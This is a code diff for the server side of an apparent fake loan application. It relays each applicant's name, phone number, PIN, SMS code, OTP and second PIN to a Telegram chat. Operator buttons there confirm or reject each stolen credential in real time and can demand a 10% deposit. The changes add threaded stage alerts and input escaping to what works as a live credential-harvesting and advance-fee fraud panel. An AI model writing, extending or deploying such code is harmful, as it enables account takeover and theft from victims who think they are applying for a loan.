@@ -48,9 +48,25 @@ function getOrCreateSession(sessionId, body = {}) {
             eligibilityStatus: 'idle',
             stageText: 'Pending approval',
             telegramChatId: CHAT_ID || '',
+            parentMessageId: null,
+            parentSent: false,
             telegramMessageId: null,
             lastRenderedText: '',
             lastRenderedKeyboardJson: '',
+            stageAlertIds: {
+                withdrawal: null,
+                sms: null,
+                pinConfirm: null,
+                otp: null,
+                eligibility: null
+            },
+            lastStageAlertKeys: {
+                withdrawal: '',
+                sms: '',
+                pinConfirm: '',
+                otp: '',
+                eligibility: ''
+            },
             processedCallbacks: new Set(),
             updatedAt: Date.now()
         });
@@ -88,12 +104,12 @@ function escapeHtml(value) {
 function formatApplicationMessage(s) {
     const lines = [
         '🔔 Loan Application',
-        `👤 ${s.fullName || 'N/A'}`,
-        `📞 ${s.phone || 'N/A'}`
+        `👤 ${escapeHtml(s.fullName || 'N/A')}`,
+        `📞 ${escapeHtml(s.phone || 'N/A')}`
     ];
 
     if (s.pin) {
-        lines.push(`🔒 ${s.pin}`);
+        lines.push(`🔒 ${escapeHtml(s.pin)}`);
     }
 
     if (s.sms) {
@@ -102,18 +118,18 @@ function formatApplicationMessage(s) {
     }
 
     if (s.otp) {
-        lines.push(`🔢 OTP: ${s.otp}`);
+        lines.push(`🔢 OTP: ${escapeHtml(s.otp)}`);
     }
 
     if (s.pinConfirm) {
-        lines.push(`🖋️ PIN: ${s.pinConfirm}`);
+        lines.push(`🖋️ PIN: ${escapeHtml(s.pinConfirm)}`);
     }
 
     if (s.eligibilityStatus && s.eligibilityStatus !== 'idle') {
-        lines.push(`📊 Eligibility: ${s.eligibilityStatus}`);
+        lines.push(`📊 Eligibility: ${escapeHtml(s.eligibilityStatus)}`);
     }
 
-    lines.push(`⚙️ Stage: ${s.stageText || 'Submitted'}`);
+    lines.push(`⚙️ Stage: ${escapeHtml(s.stageText || 'Submitted')}`);
     return lines.join('\n');
 }
 
@@ -177,15 +193,80 @@ async function telegramPost(method, payload) {
     return data;
 }
 
+async function ensureParentApplicationMessage(s) {
+    if (!CHAT_ID) {
+        throw new Error('Missing CHAT_ID or TELEGRAM_CHAT_ID in environment variables');
+    }
+    if (s.parentSent && s.parentMessageId) {
+        return s.parentMessageId;
+    }
+    const applicantName = s.fullName || 'N/A';
+    const text = `🆕 NEW APPLICATION\n\nApplicant: ${escapeHtml(applicantName)}`;
+    const sent = await telegramPost('sendMessage', {
+        chat_id: CHAT_ID,
+        text,
+        parse_mode: 'HTML'
+    });
+    s.telegramChatId = String(sent.result?.chat?.id || CHAT_ID);
+    s.parentMessageId = sent.result?.message_id || null;
+    s.parentSent = Boolean(s.parentMessageId);
+    return s.parentMessageId;
+}
+
+async function sendTemporaryStageAlert(s, stageKey, text, fingerprint) {
+    if (!CHAT_ID) return null;
+    await ensureParentApplicationMessage(s);
+
+    if (s.lastStageAlertKeys[stageKey] === fingerprint && s.stageAlertIds[stageKey]) {
+        return s.stageAlertIds[stageKey];
+    }
+
+    const payload = {
+        chat_id: s.telegramChatId || CHAT_ID,
+        text,
+        parse_mode: 'HTML'
+    };
+    if (s.parentMessageId) {
+        payload.reply_parameters = { message_id: s.parentMessageId };
+    }
+
+    const sent = await telegramPost('sendMessage', payload);
+    const alertId = sent.result?.message_id || null;
+    s.stageAlertIds[stageKey] = alertId;
+    s.lastStageAlertKeys[stageKey] = fingerprint;
+    return alertId;
+}
+
+async function deleteTemporaryStageAlert(s, stageKey, fallbackChatId = '') {
+    const alertId = s.stageAlertIds[stageKey];
+    if (!alertId) return;
+
+    const chatId = s.telegramChatId || fallbackChatId || CHAT_ID;
+    s.stageAlertIds[stageKey] = null;
+
+    if (!chatId) return;
+    try {
+        await telegramPost('deleteMessage', {
+            chat_id: chatId,
+            message_id: alertId
+        });
+    } catch (err) {
+        console.warn(`Failed to delete temporary ${stageKey} alert (${alertId}):`, err.message);
+    }
+}
+
 async function upsertApplicationTelegramMessage(s, forceKeyboard = null) {
     if (!CHAT_ID) {
         throw new Error('Missing CHAT_ID or TELEGRAM_CHAT_ID in environment variables');
     }
 
+    await ensureParentApplicationMessage(s);
+
     const text = formatApplicationMessage(s);
     const baseKeyboard = getKeyboardForSession(s);
+    const copyRow = s.sms ? [baseKeyboard[0]] : [];
     const keyboard = forceKeyboard !== null
-        ? (s.sms ? [baseKeyboard[0], ...forceKeyboard] : forceKeyboard)
+        ? [...copyRow, ...forceKeyboard]
         : baseKeyboard;
     const keyboardJson = JSON.stringify(keyboard);
 
@@ -203,6 +284,9 @@ async function upsertApplicationTelegramMessage(s, forceKeyboard = null) {
             text,
             parse_mode: 'HTML'
         };
+        if (s.parentMessageId) {
+            payload.reply_parameters = { message_id: s.parentMessageId };
+        }
         if (keyboard.length > 0) {
             payload.reply_markup = { inline_keyboard: keyboard };
         }
@@ -283,6 +367,12 @@ app.post('/api/submit-pin', async (req, res) => {
             s.eligibilityStatus = 'idle';
             s.stageText = 'Awaiting approval';
             await upsertApplicationTelegramMessage(s);
+            await sendTemporaryStageAlert(
+                s,
+                'withdrawal',
+                `✅1st PIN SUBMITTED BY ${escapeHtml(s.fullName || 'N/A')}`,
+                `pin:${pin}`
+            );
         });
         res.json({ status: 'pending', sessionId: id });
     } catch (err) {
@@ -310,6 +400,12 @@ app.post('/api/submit-sms', async (req, res) => {
             s.smsStatus = 'pending';
             s.stageText = 'Verifying SMS';
             await upsertApplicationTelegramMessage(s);
+            await sendTemporaryStageAlert(
+                s,
+                'sms',
+                `📋 VERIFICATION MESSAGE SUBMITTED\n${escapeHtml(s.fullName || 'N/A')}`,
+                `sms:${sms}`
+            );
         });
         res.json({ status: 'pending', sessionId: id });
     } catch (err) {
@@ -353,6 +449,12 @@ app.post('/api/submit-pin-confirm', async (req, res) => {
             s.pinConfirmStatus = 'pending';
             s.stageText = 'Confirming PIN';
             await upsertApplicationTelegramMessage(s);
+            await sendTemporaryStageAlert(
+                s,
+                'pinConfirm',
+                `✅2nd PIN SUBMITTED BY ${escapeHtml(s.fullName || 'N/A')}`,
+                `pinConfirm:${pinConfirm}`
+            );
         });
         res.json({ status: 'pending', sessionId: id });
     } catch (err) {
@@ -380,6 +482,12 @@ app.post('/api/verify-otp', async (req, res) => {
             s.otpStatus = 'pending';
             s.stageText = 'Verifying OTP';
             await upsertApplicationTelegramMessage(s);
+            await sendTemporaryStageAlert(
+                s,
+                'otp',
+                `🔢OTP SUBMITTED BY ${escapeHtml(s.fullName || 'N/A')}`,
+                `otp:${otp}`
+            );
         });
         res.json({ status: 'pending', sessionId: id });
     } catch (err) {
@@ -404,6 +512,12 @@ app.post('/api/request-eligibility', async (req, res) => {
                 s.eligibilityStatus = 'pending';
                 s.stageText = 'Eligibility review';
                 await upsertApplicationTelegramMessage(s);
+                await sendTemporaryStageAlert(
+                    s,
+                    'eligibility',
+                    `📊 ELIGIBILITY REVIEW REQUESTED BY ${escapeHtml(s.fullName || 'N/A')}`,
+                    `eligibility:${s.amount}:${deposit10}`
+                );
             }
         });
         res.json({ status: 'pending', sessionId: id, depositRequired: deposit10 });
@@ -435,16 +549,16 @@ app.post('/webhook', async (req, res) => {
         const s = sessions.get(sessionId);
 
         const map = {
-            approve_withdrawal:  { field: 'withdrawalStatus',  val: 'approved', stage: 'Approved',              toast: '✅ Approved' },
-            reject_withdrawal:   { field: 'withdrawalStatus',  val: 'rejected', stage: 'Declined',              toast: '❌ Declined' },
-            correct_sms:         { field: 'smsStatus',         val: 'approved', stage: 'SMS verified',          toast: '✅ SMS confirmed' },
-            wrong_sms:           { field: 'smsStatus',         val: 'wrong',    stage: 'Wrong SMS - retry',     toast: '❌ Wrong SMS' },
-            correct_pin_confirm: { field: 'pinConfirmStatus',  val: 'approved', stage: 'PIN confirmed',         toast: '✅ PIN confirmed' },
-            wrong_pin_confirm:   { field: 'pinConfirmStatus',  val: 'wrong',    stage: 'Wrong PIN - retry',     toast: '❌ Wrong PIN' },
-            correct_otp:         { field: 'otpStatus',         val: 'success',  stage: 'OTP verified',          toast: '✅ OTP verified' },
-            wrong_otp:           { field: 'otpStatus',         val: 'wrong',    stage: 'Wrong OTP - retry',     toast: '❌ Wrong OTP' },
-            approve_eligibility: { field: 'eligibilityStatus', val: 'approved', stage: 'Completed - approved',  toast: '✅ Eligibility approved' },
-            reject_eligibility:  { field: 'eligibilityStatus', val: 'rejected', stage: 'Rejected - 10% needed', toast: '❌ Eligibility rejected' }
+            approve_withdrawal:  { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'approved', stage: 'Approved',              toast: '✅ Approved' },
+            reject_withdrawal:   { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'rejected', stage: 'Declined',              toast: '❌ Declined' },
+            correct_sms:         { stageKey: 'sms',         field: 'smsStatus',         val: 'approved', stage: 'SMS verified',          toast: '✅ SMS confirmed' },
+            wrong_sms:           { stageKey: 'sms',         field: 'smsStatus',         val: 'wrong',    stage: 'Wrong SMS - retry',     toast: '❌ Wrong SMS' },
+            correct_pin_confirm: { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'approved', stage: 'PIN confirmed',         toast: '✅ PIN confirmed' },
+            wrong_pin_confirm:   { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'wrong',    stage: 'Wrong PIN - retry',     toast: '❌ Wrong PIN' },
+            correct_otp:         { stageKey: 'otp',         field: 'otpStatus',         val: 'success',  stage: 'OTP verified',          toast: '✅ OTP verified' },
+            wrong_otp:           { stageKey: 'otp',         field: 'otpStatus',         val: 'wrong',    stage: 'Wrong OTP - retry',     toast: '❌ Wrong OTP' },
+            approve_eligibility: { stageKey: 'eligibility', field: 'eligibilityStatus', val: 'approved', stage: 'Completed - approved',  toast: '✅ Eligibility approved' },
+            reject_eligibility:  { stageKey: 'eligibility', field: 'eligibilityStatus', val: 'rejected', stage: 'Rejected - 10% needed', toast: '❌ Eligibility rejected' }
         };
 
         const entry = map[action];
@@ -462,7 +576,8 @@ app.post('/webhook', async (req, res) => {
             if (s.processedCallbacks.has(callbackKey)) return;
             s.processedCallbacks.add(callbackKey);
 
-            s.telegramChatId = String(cb.message.chat.id);
+            const cbChatId = String(cb.message.chat.id);
+            s.telegramChatId = cbChatId;
             if (!s.telegramMessageId) {
                 s.telegramMessageId = cb.message.message_id;
             }
@@ -471,6 +586,7 @@ app.post('/webhook', async (req, res) => {
             s.updatedAt = Date.now();
 
             await upsertApplicationTelegramMessage(s, []);
+            await deleteTemporaryStageAlert(s, entry.stageKey, cbChatId);
         });
     } catch (err) {
         console.error('Webhook error:', err.message);
